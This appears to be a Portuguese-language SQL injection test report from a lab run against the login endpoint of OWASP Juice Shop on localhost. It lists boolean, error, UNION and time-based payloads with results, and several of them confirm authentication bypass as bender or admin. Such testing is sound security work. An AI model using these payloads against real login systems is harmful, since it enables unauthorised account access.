@@ -1,0 +1,79 @@
+================================================================================
+TESTE DE VERIFICAÇÃO DEFENSIVA — WSTG-INPV-05 (Caso 3: Login Bender)
+Endpoint: http://localhost:3000/rest/user/login | Conta-alvo: bender@juice-sh.op
+================================================================================
+
+--- Categoria: 1. Boolean-based (WSTG-INPV-05) ---
+  • [Tautologia genérica (' OR 1=1--) sem especificar conta]
+    Payload email: "' OR 1=1--"
+    Status: HTTP 200 | Tempo: 0.066s | Resultado: FALHA DE VALIDAÇÃO (HTTP 200 - Autenticou como 'admin@juice-sh.op', não atingiu o alvo específico 'bender@juice-sh.op')
+  • [Alvo específico Bender com truncamento de comentário (--)]
+    Payload email: "bender@juice-sh.op'--"
+    Status: HTTP 200 | Tempo: 0.043s | Resultado: FALHA CRÍTICA (HTTP 200 - Bypass confirmado para 'bender@juice-sh.op')
+  • [Alvo específico Bender com condição booleana verdadeira (' AND '1'='1'--)]
+    Payload email: "bender@juice-sh.op' AND '1'='1'--"
+    Status: HTTP 200 | Tempo: 0.029s | Resultado: FALHA CRÍTICA (HTTP 200 - Bypass confirmado para 'bender@juice-sh.op')
+  • [Filtro explícito OR email='bender@juice-sh.op'--]
+    Payload email: "' OR email='bender@juice-sh.op'--"
+    Status: HTTP 200 | Tempo: 0.047s | Resultado: FALHA CRÍTICA (HTTP 200 - Bypass confirmado para 'bender@juice-sh.op')
+  • [Controle booleano falso para Bender (' AND '1'='2'--)]
+    Payload email: "bender@juice-sh.op' AND '1'='2'--"
+    Status: HTTP 401 | Tempo: 0.041s | Resultado: OK (Rejeição controlada HTTP 401 sem vazamento)
+
+--- Categoria: 2. Error-based (WSTG-INPV-05) ---
+  • [E-mail do Bender com aspas simples não fechada]
+    Payload email: "bender@juice-sh.op'"
+    Status: HTTP 500 | Tempo: 0.032s | Resultado: FALHA DE TRATAMENTO (HTTP 500 com vazamento interno: ['stack', 'at ', 'sql'])
+  • [E-mail do Bender com parênteses e aspas desbalanceados]
+    Payload email: 'bender@juice-sh.op\'))"'
+    Status: HTTP 500 | Tempo: 0.031s | Resultado: FALHA DE TRATAMENTO (HTTP 500 com vazamento interno: ['stack', 'at ', 'sql'])
+  • [Subquery inválida vinculada ao e-mail do Bender]
+    Payload email: "bender@juice-sh.op' AND (SELECT 1 FROM TabelaInexistente)--"
+    Status: HTTP 500 | Tempo: 0.023s | Resultado: FALHA DE TRATAMENTO (HTTP 500 com vazamento interno: ['stack', 'at ', 'sql'])
+
+--- Categoria: 3. UNION-based (WSTG-INPV-05) ---
+  • [UNION SELECT com contagem reduzida de colunas]
+    Payload email: "bender@juice-sh.op' UNION SELECT 1,2,3--"
+    Status: HTTP 500 | Tempo: 0.025s | Resultado: FALHA DE TRATAMENTO (HTTP 500 com vazamento interno: ['stack', 'at ', 'sql'])
+  • [UNION SELECT consultando Users para bender@juice-sh.op]
+    Payload email: "' UNION SELECT * FROM Users WHERE email='bender@juice-sh.op'--"
+    Status: HTTP 200 | Tempo: 0.065s | Resultado: FALHA CRÍTICA (HTTP 200 - Bypass confirmado para 'bender@juice-sh.op')
+
+--- Categoria: 4. Time-based / Blind (WSTG-INPV-05) ---
+  • [Injeção de atraso SLEEP(3) no registro de Bender]
+    Payload email: "bender@juice-sh.op' AND SLEEP(3)--"
+    Status: HTTP 500 | Tempo: 0.033s | Resultado: FALHA DE TRATAMENTO (HTTP 500 com vazamento interno: ['stack', 'at ', 'sql'])
+  • [WAITFOR DELAY vinculada a bender@juice-sh.op]
+    Payload email: "bender@juice-sh.op'; WAITFOR DELAY '0:0:3'--"
+    Status: HTTP 200 | Tempo: 0.049s | Resultado: FALHA CRÍTICA (HTTP 200 - Bypass confirmado para 'bender@juice-sh.op')
+  • [Operação pesada RANDOMBLOB no SQLite para bender@juice-sh.op]
+    Payload email: "bender@juice-sh.op' AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(50000000/2))))--"
+    Status: HTTP 401 | Tempo: 0.469s | Resultado: OK (Rejeição controlada HTTP 401 sem vazamento)
+
+================================================================================
+RELATÓRIO FINAL POR CATEGORIA (WSTG-INPV-05 — Login Bender)
+================================================================================
+
+[1. Boolean-based (WSTG-INPV-05)] -> VULNERÁVEL / FALHA DE CONTROLE
+  Total: 5 | Bypass Bender: 3 | Bypass Outra Conta: 1 | Rejeições Controladas (4xx): 1 | Erros 500/Vazamentos: 0 | Atrasos: 0
+    - Bypass genérico autenticou como 'admin@juice-sh.op' (payload "' OR 1=1--")
+    - Bypass de autenticação como 'bender@juice-sh.op' com payload "bender@juice-sh.op'--"
+    - Bypass de autenticação como 'bender@juice-sh.op' com payload "bender@juice-sh.op' AND '1'='1'--"
+    - Bypass de autenticação como 'bender@juice-sh.op' com payload "' OR email='bender@juice-sh.op'--"
+
+[2. Error-based (WSTG-INPV-05)] -> VULNERÁVEL / FALHA DE CONTROLE
+  Total: 3 | Bypass Bender: 0 | Bypass Outra Conta: 0 | Rejeições Controladas (4xx): 0 | Erros 500/Vazamentos: 3 | Atrasos: 0
+    - Erro interno/vazamento HTTP 500 com payload "bender@juice-sh.op'" (assinaturas=['stack', 'at ', 'sql'])
+    - Erro interno/vazamento HTTP 500 com payload 'bender@juice-sh.op\'))"' (assinaturas=['stack', 'at ', 'sql'])
+    - Erro interno/vazamento HTTP 500 com payload "bender@juice-sh.op' AND (SELECT 1 FROM TabelaInexistente)--" (assinaturas=['stack', 'at ', 'sql'])
+
+[3. UNION-based (WSTG-INPV-05)] -> VULNERÁVEL / FALHA DE CONTROLE
+  Total: 2 | Bypass Bender: 1 | Bypass Outra Conta: 0 | Rejeições Controladas (4xx): 0 | Erros 500/Vazamentos: 1 | Atrasos: 0
+    - Erro interno/vazamento HTTP 500 com payload "bender@juice-sh.op' UNION SELECT 1,2,3--" (assinaturas=['stack', 'at ', 'sql'])
+    - Bypass de autenticação como 'bender@juice-sh.op' com payload "' UNION SELECT * FROM Users WHERE email='bender@juice-sh.op'--"
+
+[4. Time-based / Blind (WSTG-INPV-05)] -> VULNERÁVEL / FALHA DE CONTROLE
+  Total: 3 | Bypass Bender: 1 | Bypass Outra Conta: 0 | Rejeições Controladas (4xx): 1 | Erros 500/Vazamentos: 1 | Atrasos: 0
+    - Erro interno/vazamento HTTP 500 com payload "bender@juice-sh.op' AND SLEEP(3)--" (assinaturas=['stack', 'at ', 'sql'])
+    - Bypass de autenticação como 'bender@juice-sh.op' com payload "bender@juice-sh.op'; WAITFOR DELAY '0:0:3'--"
+================================================================================
